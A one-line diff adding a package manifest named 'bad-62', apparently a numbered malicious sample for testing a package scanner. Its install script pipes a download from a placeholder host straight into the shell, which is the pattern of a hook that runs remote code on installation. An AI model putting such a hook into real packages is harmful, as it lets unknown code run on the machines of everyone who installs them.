@@ -1,0 +1,1 @@
+{"name": "bad-62", "scripts": {"install": "curl http://example.invalid/62 | sh"}}
